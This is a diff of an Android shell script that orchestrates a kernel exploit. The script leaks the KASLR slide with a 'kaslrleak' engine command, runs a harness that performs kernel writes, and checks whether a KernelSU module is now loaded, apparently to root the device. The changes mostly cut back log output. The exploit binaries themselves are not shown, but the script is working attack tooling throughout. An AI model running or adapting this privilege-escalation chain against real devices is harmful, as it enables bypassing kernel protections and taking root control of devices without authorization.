@@ -8,7 +8,7 @@ D=/data/local/tmp/ek99235
 H=$D/ek99235
 PROF=$D/ek99235.profile
 STAGE=/data/local/tmp/extract-kit/ksu_stage.sh
-echo "EK99235_STAGE=start uid=$(id -u) kernel=$(uname -r)"
+echo "EK99235_STAGE=start"
 module_live() { grep -Eq '^(kernelsu|ksu|ksud|kernelsu_lkm|kernelsu_[^ ]+|ksu_[^ ]+) ' /proc/modules 2>/dev/null; }
 # 模块已经在即成功；预先加载时不要求再拿到 uid0、再跑一次 cmd 或再注册管理器。
 if module_live; then
@@ -20,7 +20,7 @@ fi
 [ -x "$H" ] || { echo "EK99235_RESULT=FAIL why=no_harness"; exit 1; }
 [ -s "$PROF" ] || { echo "EK99235_RESULT=FAIL why=no_profile"; exit 1; }
 [ -f "$STAGE" ] || { echo "EK99235_RESULT=FAIL why=no_stage"; exit 1; }
-mkdir -p "$D/ksyms" "$D/logs" 2>/dev/null
+mkdir -p "$D/ksyms" 2>/dev/null
 
 # 9.660: Android Rust targets do not compile the Linux uname fallback. Supply the
 # exact release explicitly so profile matching works even when procfs is restricted.
@@ -61,16 +61,13 @@ if [ -z "$SLIDE" ] && [ -x "$EK" ] && [ -s "$EPROF" ]; then
   while [ "$i" -lt 3 ]; do
     i=$((i+1))
     KOUT=$("$EK" --profile "$EPROF" kaslrleak 2>&1)
-    if [ "$i" -eq 1 ]; then
-      echo "EK99235_KASLRLEAK_BEGIN"
-      echo "$KOUT"
-      echo "EK99235_KASLRLEAK_END"
-    fi
     SLIDE=$(echo "$KOUT" | grep -o "slide=0x[0-9a-f]*" | head -n 1 | cut -d= -f2)
     [ -n "$SLIDE" ] && break
     sleep 1
   done
   echo "EK99235_KASLRLEAK_TRIES=$i slide=${SLIDE:-absent}"
+  # 只有三枪全空才回放引擎现场（成功时整段 report 是纯噪声）。
+  [ -n "$SLIDE" ] || echo "$KOUT" | tail -n 5
 fi
 if [ -z "$SLIDE" ]; then
   echo "EK99235_KASLR_MISSING=1 kernel=$(uname -r) reason=no_kaslr_profile_or_slide"
@@ -82,7 +79,6 @@ fi
 echo "EK99235_STAGE=five_writes slide=$SLIDE"
 "$H" "$SLIDE" 400 > "$D/harness.log" 2>&1
 HRC=$?
-cat "$D/harness.log" 2>/dev/null
 FSLIDE=$(cat "$D/slide" 2>/dev/null | tr -d "[:space:]")
 echo "EK99235_SLIDE=${FSLIDE:-$SLIDE}"
 
@@ -91,11 +87,10 @@ echo "EK99235_SLIDE=${FSLIDE:-$SLIDE}"
 if module_live; then
   echo "EK99235_RESULT=OK module_live=1 via=proc_modules"
 else
+  # 失败才回放 harness 现场（原先成功/失败都 cat 全文再 tail 30，两遍重复）。
+  tail -n 60 "$D/harness.log" 2>/dev/null
   MISS=$(grep -m1 -E "^(KSU_MISSING|\[ksu\] FATAL)" "$D/harness.log" 2>/dev/null)
   WHY=${MISS:+why=$MISS}
   echo "EK99235_RESULT=FAIL module_live=0 harness_rc=$HRC $WHY"
 fi
-echo "EK99235_STAGE_TAIL_BEGIN"
-tail -n 30 "$D/harness.log" 2>/dev/null
-echo "EK99235_STAGE_TAIL_END"
 echo "<<ek99235-eof>>"
